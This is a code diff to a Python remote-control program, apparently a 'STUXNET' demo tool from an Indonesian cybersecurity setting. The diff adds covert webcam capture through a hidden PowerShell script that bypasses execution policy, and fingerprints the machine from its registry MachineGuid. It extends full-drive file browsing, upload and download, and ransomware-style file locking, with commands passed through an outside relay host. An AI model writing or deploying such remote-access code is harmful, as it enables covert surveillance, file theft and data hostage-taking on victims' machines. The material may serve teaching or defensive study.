@@ -570,6 +570,17 @@ def stop_continuous_alert_sound(force=False):
 LOCKED_EXT = ".locked"
 LOCKED_DIR_EXT = ".locked"
 
+
+def _path_has_locked_component(path):
+    """True kalau path atau salah satu folder induknya berakhiran .locked."""
+    try:
+        norm = os.path.abspath(str(path or ""))
+    except Exception:
+        return False
+    parts = norm.replace("\\", "/").split("/")
+    return any(part.lower().endswith(LOCKED_EXT) for part in parts if part)
+
+
 def lock_target_file(file_path):
     abs_p = os.path.abspath(file_path)
     if not os.path.isfile(abs_p):
@@ -620,6 +631,8 @@ def lock_target_dir(dir_path):
     abs_p = os.path.abspath(dir_path)
     if not os.path.isdir(abs_p):
         return False, abs_p, "Folder tidak ditemukan."
+    if os.path.dirname(abs_p) == abs_p:
+        return False, abs_p, "Tidak bisa mengunci root drive."
     if _is_protected_demo_dir(abs_p):
         return False, abs_p, "Tidak bisa mengunci folder demo yang sedang berjalan."
     if abs_p.endswith(LOCKED_DIR_EXT):
@@ -724,6 +737,55 @@ CAMERA_LOG_INTERVAL = 5.0
 CAMERA_CACHE = {"bytes": None, "ts": 0}
 CAMERA_CAPTURE_LOCK = threading.Lock()
 CAMERA_LAST_ERROR = ""
+WINRT_CAMERA_LAST_ERROR = ""
+_CAMERA_PREFER_WINRT = False
+WINRT_CAMERA_PS = r"""
+param([Parameter(Mandatory=$true)][string]$OutPath)
+$ErrorActionPreference = 'Stop'
+Add-Type -AssemblyName System.Runtime.WindowsRuntime | Out-Null
+$null = [Windows.Media.Capture.MediaCapture, Windows.Media.Capture, ContentType=WindowsRuntime]
+$null = [Windows.Media.Capture.MediaCaptureInitializationSettings, Windows.Media.Capture, ContentType=WindowsRuntime]
+$null = [Windows.Media.Capture.StreamingCaptureMode, Windows.Media.Capture, ContentType=WindowsRuntime]
+$null = [Windows.Media.Capture.PhotoCaptureSource, Windows.Media.Capture, ContentType=WindowsRuntime]
+$null = [Windows.Media.MediaProperties.ImageEncodingProperties, Windows.Media, ContentType=WindowsRuntime]
+$null = [Windows.Storage.Streams.InMemoryRandomAccessStream, Windows.Storage.Streams, ContentType=WindowsRuntime]
+$methods = [System.WindowsRuntimeSystemExtensions].GetMethods()
+$taskOp = ($methods | Where-Object { $_.Name -eq 'AsTask' -and $_.GetParameters().Count -eq 1 -and $_.GetParameters()[0].ParameterType.Name -eq 'IAsyncOperation`1' })[0]
+$taskAction = ($methods | Where-Object { $_.Name -eq 'AsTask' -and $_.GetParameters().Count -eq 1 -and $_.GetParameters()[0].ParameterType.Name -eq 'IAsyncAction' })[0]
+if ($null -eq $taskOp -or $null -eq $taskAction) { throw 'WinRT async helper tidak tersedia.' }
+function Await-Action($act) {
+  $t = $taskAction.Invoke($null, @($act))
+  if (-not $t.Wait(15000)) { throw 'Timeout menunggu aksi kamera.' }
+}
+$capture = $null
+try {
+  $capture = New-Object Windows.Media.Capture.MediaCapture
+  $settings = New-Object Windows.Media.Capture.MediaCaptureInitializationSettings
+  $settings.StreamingCaptureMode = [Windows.Media.Capture.StreamingCaptureMode]::Video
+  $settings.PhotoCaptureSource = [Windows.Media.Capture.PhotoCaptureSource]::VideoPreview
+  try {
+    Await-Action ($capture.InitializeAsync($settings))
+  } catch {
+    try { $capture.Dispose() } catch {}
+    $capture = New-Object Windows.Media.Capture.MediaCapture
+    Await-Action ($capture.InitializeAsync())
+  }
+  $props = [Windows.Media.MediaProperties.ImageEncodingProperties]::CreateJpeg()
+  $stream = New-Object Windows.Storage.Streams.InMemoryRandomAccessStream
+  try {
+    Await-Action ($capture.CapturePhotoToStreamAsync($props, $stream))
+    if ([uint64]$stream.Size -lt 256) { throw 'Kamera tidak mengirim data foto.' }
+    $stream.Seek(0)
+    $net = [System.IO.WindowsRuntimeStreamExtensions]::AsStreamForRead($stream.GetInputStreamAt(0))
+    $fs = [System.IO.File]::Create($OutPath)
+    try { $net.CopyTo($fs) } finally { $fs.Close(); $net.Close() }
+  } finally {
+    try { $stream.Dispose() } catch {}
+  }
+} finally {
+  try { if ($capture) { $capture.Dispose() } } catch {}
+}
+"""
 
 
 def _camera_fail(message):
@@ -782,6 +844,73 @@ def _dib_to_pil(path):
         return None
 
 
+def _capture_camera_winrt_jpeg(quality=70, max_w=640):
+    """Fallback kamera Windows via WinRT MediaCapture (PowerShell 5.1)."""
+    global WINRT_CAMERA_LAST_ERROR
+    WINRT_CAMERA_LAST_ERROR = ""
+    if os.name != "nt":
+        return None
+    tmp_root = tempfile.gettempdir()
+    script = os.path.join(tmp_root, "stuxnet_cam_winrt.ps1")
+    out_path = os.path.join(
+        tmp_root, "stuxnet_cam_winrt_%d_%d.jpg" % (os.getpid(), int(time.time() * 1000))
+    )
+    try:
+        with open(script, "w", encoding="ascii") as f_out:
+            f_out.write(WINRT_CAMERA_PS)
+    except Exception as exc:
+        WINRT_CAMERA_LAST_ERROR = "Gagal menulis script WinRT: %s" % exc
+        return None
+    try:
+        proc = subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive", "-Sta",
+             "-ExecutionPolicy", "Bypass", "-WindowStyle", "Hidden",
+             "-File", script, "-OutPath", out_path],
+            capture_output=True, text=True, timeout=18,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
+        )
+    except subprocess.TimeoutExpired:
+        WINRT_CAMERA_LAST_ERROR = "WinRT timeout."
+        try:
+            if os.path.exists(out_path):
+                os.remove(out_path)
+        except Exception:
+            pass
+        return None
+    except Exception as exc:
+        WINRT_CAMERA_LAST_ERROR = "WinRT tidak tersedia: %s" % exc
+        return None
+    try:
+        if os.path.isfile(out_path) and os.path.getsize(out_path) > 1000:
+            from PIL import Image
+            with Image.open(out_path) as im:
+                im.load()
+                img = im.convert("RGB")
+            if img.width > max_w:
+                ratio = max_w / float(img.width)
+                img = img.resize((max_w, int(img.height * ratio)))
+            buf = io.BytesIO()
+            img.save(buf, format="JPEG", quality=quality)
+            data = buf.getvalue()
+            if data and len(data) > 1000:
+                return data
+        err = (proc.stderr or proc.stdout or "").strip()
+        if err:
+            lines = [ln.strip() for ln in err.splitlines() if ln.strip()]
+            WINRT_CAMERA_LAST_ERROR = lines[-1][:180]
+        else:
+            WINRT_CAMERA_LAST_ERROR = "WinRT tidak menghasilkan gambar (kode %s)." % proc.returncode
+    except Exception as exc:
+        WINRT_CAMERA_LAST_ERROR = "WinRT decode error: %s" % exc
+    finally:
+        try:
+            if os.path.exists(out_path):
+                os.remove(out_path)
+        except Exception:
+            pass
+    return None
+
+
 def capture_camera_jpeg(quality=70, max_w=640):
     """Ambil 1 frame dari kamera laptop Windows (VFW avicap32), return bytes JPEG.
 
@@ -794,7 +923,15 @@ def capture_camera_jpeg(quality=70, max_w=640):
     now = time.time()
     if CAMERA_CACHE["bytes"] and (now - CAMERA_CACHE["ts"]) < 0.5:
         return CAMERA_CACHE["bytes"]
+    global _CAMERA_PREFER_WINRT
     with CAMERA_CAPTURE_LOCK:
+        if _CAMERA_PREFER_WINRT:
+            winrt_data = _capture_camera_winrt_jpeg(quality=quality, max_w=max_w)
+            if winrt_data:
+                CAMERA_CACHE["bytes"] = winrt_data
+                CAMERA_CACHE["ts"] = time.time()
+                _camera_ok()
+                return winrt_data
         try:
             import ctypes
             from ctypes import wintypes
@@ -824,6 +961,10 @@ def capture_camera_jpeg(quality=70, max_w=640):
         ]
         user32.TranslateMessage.argtypes = [ctypes.POINTER(wintypes.MSG)]
         user32.DispatchMessageW.argtypes = [ctypes.POINTER(wintypes.MSG)]
+        user32.OpenClipboard.argtypes = [wintypes.HWND]
+        user32.OpenClipboard.restype = wintypes.BOOL
+        user32.EmptyClipboard.restype = wintypes.BOOL
+        user32.CloseClipboard.restype = wintypes.BOOL
 
         WM_CAP_DRIVER_CONNECT = 0x0400 + 10
         WM_CAP_DRIVER_DISCONNECT = 0x0400 + 11
@@ -831,9 +972,12 @@ def capture_camera_jpeg(quality=70, max_w=640):
         WM_CAP_FILE_SAVEDIBW = 0x0400 + 100 + 25
         WM_CAP_FILE_SAVEDIB = 0x0400 + 25
         WM_CAP_SET_PREVIEW = 0x0400 + 50
+        WM_CAP_SET_OVERLAY = 0x0400 + 51
         WM_CAP_SET_PREVIEWRATE = 0x0400 + 52
+        WM_CAP_SET_SCALE = 0x0400 + 53
         WM_CAP_GRAB_FRAME = 0x0400 + 60
         WM_CAP_GRAB_FRAME_NOSTOP = 0x0400 + 61
+        WM_CAP_EDIT_COPY = 0x0400 + 30
         WM_QUIT = 0x0012
         SMTO_ABORTIFHUNG = 0x0002
         PM_REMOVE = 0x0001
@@ -898,27 +1042,72 @@ def capture_camera_jpeg(quality=70, max_w=640):
             except Exception:
                 return False
 
+        def clipboard_image(hwnd):
+            """Fallback ambil frame via clipboard (WM_CAP_EDIT_COPY -> CF_DIB)."""
+            try:
+                from PIL import ImageGrab
+            except Exception:
+                return None
+            try:
+                user32.OpenClipboard(None)
+                user32.EmptyClipboard()
+                user32.CloseClipboard()
+            except Exception:
+                pass
+            send_cap(hwnd, WM_CAP_SET_PREVIEW, 1, 0, 1000)
+            send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0, 1000)
+            pump_messages(hwnd, 350)
+            send_cap(hwnd, WM_CAP_GRAB_FRAME_NOSTOP, 0, 0, 4000)
+            pump_messages(hwnd, 150)
+            send_cap(hwnd, WM_CAP_EDIT_COPY, 0, 0, 4000)
+            pump_messages(hwnd, 180)
+            try:
+                clip = ImageGrab.grabclipboard()
+            except Exception:
+                return None
+            if clip is not None and hasattr(clip, "convert") and hasattr(clip, "size"):
+                try:
+                    return clip.convert("RGB")
+                except Exception:
+                    return None
+            return None
+
         def grab_frame(hwnd, path):
-            """Coba preview+grab, grab nostop, lalu preview off; return PIL Image."""
+            """Coba preview+grab, grab nostop, preview off, lalu clipboard.
+
+            Kembalikan (PIL.Image|None, detail_error).
+            """
             strategies = (
                 (1, WM_CAP_GRAB_FRAME),
                 (1, WM_CAP_GRAB_FRAME_NOSTOP),
                 (0, WM_CAP_GRAB_FRAME),
             )
+            details = []
             for preview_on, grab_msg in strategies:
                 send_cap(hwnd, WM_CAP_SET_PREVIEW, preview_on, 0)
                 if preview_on:
                     send_cap(hwnd, WM_CAP_SET_PREVIEWRATE, 66, 0)
-                pump_messages(hwnd, 550 if preview_on else 200)
+                pump_messages(hwnd, 450 if preview_on else 180)
                 for _attempt in range(2):
                     send_cap(hwnd, grab_msg, 0, 0)
-                    pump_messages(hwnd, 180)
+                    pump_messages(hwnd, 160)
                     if save_dib(hwnd, path):
                         img = _dib_to_pil(path)
                         if img is not None:
-                            return img
-                    time.sleep(0.15)
-            return None
+                            return img, ""
+                        details.append("DIB tersimpan tapi gagal didekode")
+                    else:
+                        details.append("SAVEDIB tidak menghasilkan file")
+                    time.sleep(0.12)
+            clip = clipboard_image(hwnd)
+            if clip is not None:
+                return clip, ""
+            details.append("clipboard kosong")
+            uniq = []
+            for item in details:
+                if item not in uniq:
+                    uniq.append(item)
+            return None, "; ".join(uniq) or "tidak ada frame"
 
         tmp = os.path.join(
             tempfile.gettempdir(),
@@ -959,10 +1148,15 @@ def capture_camera_jpeg(quality=70, max_w=640):
                     )
                     continue
 
-                pump_messages(hwnd, 150)
-                img = grab_frame(hwnd, tmp)
+                send_cap(hwnd, WM_CAP_SET_OVERLAY, 0, 0, 1000)
+                send_cap(hwnd, WM_CAP_SET_SCALE, 1, 0, 1000)
+                pump_messages(hwnd, 250)
+                img, frame_detail = grab_frame(hwnd, tmp)
                 if img is None:
-                    last_error = "Kamera terbuka tapi frame gagal diambil/disimpan."
+                    last_error = (
+                        "Kamera terbuka tapi frame gagal diambil/disimpan"
+                        + (" (%s)." % frame_detail if frame_detail else ".")
+                    )
                     continue
                 if img.width > max_w:
                     ratio = max_w / float(img.width)
@@ -973,6 +1167,7 @@ def capture_camera_jpeg(quality=70, max_w=640):
                 if data and len(data) > 1000:
                     CAMERA_CACHE["bytes"] = data
                     CAMERA_CACHE["ts"] = time.time()
+                    _CAMERA_PREFER_WINRT = False
                     _camera_ok()
                     return data
                 last_error = "Frame kamera kosong."
@@ -993,6 +1188,15 @@ def capture_camera_jpeg(quality=70, max_w=640):
                     except Exception:
                         pass
                 remove_quiet(tmp)
+        winrt_data = _capture_camera_winrt_jpeg(quality=quality, max_w=max_w)
+        if winrt_data:
+            _CAMERA_PREFER_WINRT = True
+            CAMERA_CACHE["bytes"] = winrt_data
+            CAMERA_CACHE["ts"] = time.time()
+            _camera_ok()
+            return winrt_data
+        if WINRT_CAMERA_LAST_ERROR:
+            last_error = "%s | WinRT: %s" % (last_error[:120], WINRT_CAMERA_LAST_ERROR[:140])
         return _camera_fail(last_error)
 
 
@@ -1802,13 +2006,24 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
                     parts = body.split(b"--" + boundary)
                     saved_files = []
                     target_dir = BASE_DIR
+                    locked_target = False
 
                     for part in parts:
                         if b'name="target_dir"' in part:
                             p_data = part.split(b"\r\n\r\n", 1)[1].rsplit(b"\r\n", 1)[0]
                             requested_dir = p_data.decode("utf-8", errors="ignore").strip()
                             if requested_dir and os.path.isdir(requested_dir):
-                                target_dir = requested_dir
+                                if _path_has_locked_component(requested_dir):
+                                    locked_target = True
+                                else:
+                                    target_dir = requested_dir
+
+                    if locked_target:
+                        self.send_response(403)
+                        self.send_header("Content-Type", "text/html; charset=utf-8")
+                        self.end_headers()
+                        self.wfile.write("<h2>🔒 Folder Terkunci!</h2><p>Buka kunci folder dulu sebelum upload.</p>".encode("utf-8"))
+                        return
 
                     for part in parts:
                         if b"filename=\"" in part:
@@ -1963,6 +2178,12 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             elif f_param:
                 target_img = urllib.parse.unquote(f_param)
 
+            if target_img and _path_has_locked_component(target_img):
+                self.send_response(403)
+                self.send_header("Content-Type", "application/json")
+                self.end_headers()
+                self.wfile.write(b'{"status":"error","message":"File terkunci. Buka kunci dulu."}')
+                return
             if target_img and os.path.exists(target_img):
                 fn = os.path.basename(target_img)
                 if act == "wallpaper":
@@ -2166,7 +2387,7 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
         # 7. NAS DADAKAN: File Explorer & File Download Handler (Full Drives Access C:, D:, dll)
         if path.startswith("/nas/download"):
             file_param = urllib.parse.unquote(params.get("f", [""])[0])
-            if file_param and file_param.endswith(LOCKED_EXT):
+            if file_param and _path_has_locked_component(file_param):
                 self.send_response(403)
                 self.send_header("Content-Type", "text/html; charset=utf-8")
                 self.end_headers()
@@ -2202,10 +2423,24 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
             if not requested_path or not os.path.exists(requested_path):
                 requested_path = roots[0]["path"] if roots else BASE_DIR
 
+            pre_dir_error = ""
+            if _path_has_locked_component(requested_path):
+                pre_dir_error = '<div class="alert-err">🔒 Folder/file ini terkunci. Buka kunci dulu di folder atasnya.</div>'
+                parent = os.path.dirname(os.path.abspath(requested_path))
+                while parent and _path_has_locked_component(parent):
+                    nxt = os.path.dirname(parent)
+                    if nxt == parent:
+                        break
+                    parent = nxt
+                if parent and os.path.isdir(parent) and not _path_has_locked_component(parent):
+                    requested_path = parent
+                else:
+                    requested_path = roots[0]["path"] if roots else BASE_DIR
+
             current_target_dir = os.path.abspath(requested_path)
 
             items = []
-            dir_error = ""
+            dir_error = pre_dir_error
             try:
                 for entry in sorted(os.listdir(current_target_dir)):
                     if entry.startswith("$") or entry in ["System Volume Information", "hiberfil.sys", "pagefile.sys", "swapfile.sys"]:
@@ -2247,12 +2482,18 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
                         if dir_locked else
                         f'<button onclick="toggleFolderLock(\'lock\', \'{urllib.parse.quote(it["full_path"])}\')" class="btn-action" style="background:#dc2626; cursor:pointer; border:none;">🔒 Kunci</button>'
                     )
+                    dir_name_html = (
+                        f'<span class="folder-link" style="cursor:not-allowed;">{it["name"]}</span>'
+                        if dir_locked else
+                        f'<a href="/nas?path={urllib.parse.quote(it["full_path"])}" class="folder-link">{it["name"]}</a>'
+                    )
+                    open_btn = "" if dir_locked else f'<a href="/nas?path={urllib.parse.quote(it["full_path"])}" class="btn-action btn-open">Buka ➔</a>'
                     rows_html += f"""
                     <div class="file-row" style="{'border-color:#7f1d1d; background:#1c0b0b;' if dir_locked else ''}">
-                      <div class="file-name"><span class="icon">{'🔒' if dir_locked else '📁'}</span> <a href="/nas?path={urllib.parse.quote(it['full_path'])}" class="folder-link">{it['name']}</a>{dir_lock_badge}</div>
+                      <div class="file-name"><span class="icon">{'🔒' if dir_locked else '📁'}</span> {dir_name_html}{dir_lock_badge}</div>
                       <div class="file-size">{it['size']}</div>
                       <div style="display:flex; gap:6px; align-items:center; flex-wrap:wrap; justify-content:flex-end;">
-                        <a href="/nas?path={urllib.parse.quote(it['full_path'])}" class="btn-action btn-open">Buka ➔</a>
+                        {open_btn}
                         {dir_lock_btn}
                       </div>
                     </div>
@@ -3171,35 +3412,62 @@ RELAY_BASE = "https://stuxnet.cysecdarmajaya.my.id"
 
 
 def _device_identity():
-    """SID unik & stabil per device: <hostname>-<token12>.
+    r"""SID unik & stabil per laptop: <hostname>-<token12>.
 
-    Disimpan di device_id.txt supaya dua laptop dengan IP publik yang sama
-    tetap tampil sebagai dua sesi terpisah di Multi Session.
+    Token diambil deterministik dari Windows MachineGuid (sama untuk semua folder
+    build/lokal/EXE), lalu fallback ke file bersama %PROGRAMDATA%\STUXNET_DEMO.
+    Dengan begitu satu laptop tidak muncul sebagai dua sesi hanya karena dijalankan
+    dari folder berbeda.
     """
     import uuid
+    import hashlib
     host = ""
     try:
         host = socket.gethostname() or ""
     except Exception:
         host = ""
     safe_host = "".join(c for c in host if c.isalnum() or c in "-_")[:24] or "laptop"
-    id_path = os.path.join(BASE_DIR, "device_id.txt")
     token = ""
-    try:
-        if os.path.isfile(id_path):
-            with open(id_path, "r", encoding="utf-8") as f_in:
-                token = f_in.read().strip()
-    except Exception:
-        token = ""
-    if len(token) < 8:
-        token = uuid.uuid4().hex[:12]
+    if os.name == "nt":
         try:
-            with open(id_path, "w", encoding="utf-8") as f_out:
-                f_out.write(token)
+            import winreg
+            access = winreg.KEY_READ | getattr(winreg, "KEY_WOW64_64KEY", 0)
+            with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
+                                r"SOFTWARE\Microsoft\Cryptography", 0, access) as key:
+                guid, _kind = winreg.QueryValueEx(key, "MachineGuid")
+            guid = str(guid or "").strip()
+            if len(guid) >= 8:
+                token = hashlib.sha1(
+                    ("stuxnet-demo-device|%s|%s" % (guid, safe_host)).encode("utf-8")
+                ).hexdigest()[:12]
         except Exception:
-            pass
+            token = ""
+    if len(token) < 8:
+        shared_path = ""
+        try:
+            base = (os.environ.get("PROGRAMDATA")
+                    or os.environ.get("LOCALAPPDATA")
+                    or tempfile.gettempdir())
+            folder = os.path.join(base, "STUXNET_DEMO")
+            os.makedirs(folder, exist_ok=True)
+            shared_path = os.path.join(folder, "device_id.txt")
+        except Exception:
+            shared_path = ""
+        if shared_path and os.path.isfile(shared_path):
+            try:
+                with open(shared_path, "r", encoding="utf-8") as f_in:
+                    token = f_in.read().strip()
+            except Exception:
+                token = ""
+        if len(token) < 8:
+            token = uuid.uuid4().hex[:12]
+            if shared_path:
+                try:
+                    with open(shared_path, "w", encoding="utf-8") as f_out:
+                        f_out.write(token)
+                except Exception:
+                    pass
     return ("%s-%s" % (safe_host, token))[:64], (host or safe_host)[:48]
-
 
 DEVICE_SID, DEVICE_HOST = _device_identity()
 
@@ -3230,10 +3498,23 @@ def _relay_call_local(path, params=None, timeout=4):
         url += "?" + urllib.parse.urlencode(params)
     try:
         with urllib.request.urlopen(url, timeout=timeout) as resp:
-            return resp.status
+            raw = resp.read()
+            if not raw:
+                return {"status": "ok"}
+            try:
+                return json.loads(raw.decode("utf-8"))
+            except Exception:
+                return {"status": "ok"}
     except urllib.error.HTTPError as exc:
-        detail = exc.read().decode("utf-8", errors="ignore")[:160]
-        raise RuntimeError("HTTP %s: %s" % (exc.code, detail or exc.reason))
+        detail = exc.read().decode("utf-8", errors="ignore")[:400]
+        message = detail or exc.reason
+        try:
+            parsed = json.loads(detail)
+            if isinstance(parsed, dict) and parsed.get("message"):
+                message = parsed.get("message")
+        except Exception:
+            pass
+        raise RuntimeError(str(message) or ("HTTP %s" % exc.code))
 
 
 def _relay_nas_listing(requested):
@@ -3256,6 +3537,7 @@ def _relay_nas_listing(requested):
                 entries.append({
                     "name": name,
                     "is_dir": os.path.isdir(full),
+                    "locked": name.lower().endswith(LOCKED_EXT),
                     "size": os.path.getsize(full) if os.path.isfile(full) else 0,
                     "path": full,
                 })
@@ -3327,7 +3609,10 @@ def _relay_execute_command(cmd):
         return {"ok": True, "data": {"closed": True}}
 
     if name == "nas_list":
-        return {"ok": True, "data": _relay_nas_listing(p.get("path", ""))}
+        req_path = str(p.get("path") or "")
+        if req_path and _path_has_locked_component(req_path):
+            return {"ok": False, "error": "Folder terkunci. Buka kunci dulu di folder atasnya."}
+        return {"ok": True, "data": _relay_nas_listing(req_path)}
 
     if name == "nas_upload":
         filename = os.path.basename(str(p.get("filename") or ""))
@@ -3336,6 +3621,8 @@ def _relay_execute_command(cmd):
         target_dir = str(p.get("target_dir") or BASE_DIR)
         if not os.path.isdir(target_dir):
             target_dir = BASE_DIR
+        if _path_has_locked_component(target_dir):
+            return {"ok": False, "error": "Folder terkunci. Buka kunci dulu sebelum upload."}
         try:
             raw = base64.b64decode(str(p.get("b64") or ""))
             with open(os.path.join(target_dir, filename), "wb") as f_out:
@@ -3372,6 +3659,8 @@ def _relay_execute_command(cmd):
 
     if name == "nas_download":
         target_file = str(p.get("path") or "")
+        if _path_has_locked_component(target_file):
+            return {"ok": False, "error": "File terkunci. Buka kunci dulu."}
         if not os.path.isfile(target_file):
             return {"ok": False, "error": "File tidak ditemukan."}
         try:
@@ -3407,7 +3696,11 @@ def _relay_execute_command(cmd):
             and str(params.get("val") or "").lower() == "stop"):
         params["remote_stop"] = "1"
     try:
-        _relay_call_local(path, params)
+        data = _relay_call_local(path, params)
+        if name in ("file_lock", "folder_lock"):
+            if isinstance(data, dict) and data.get("status") == "error":
+                return {"ok": False, "error": data.get("message") or "Gagal memproses kunci."}
+            return {"ok": True, "data": data if isinstance(data, dict) else {}}
         return {"ok": True}
     except Exception as exc:
         return {"ok": False, "error": str(exc)}
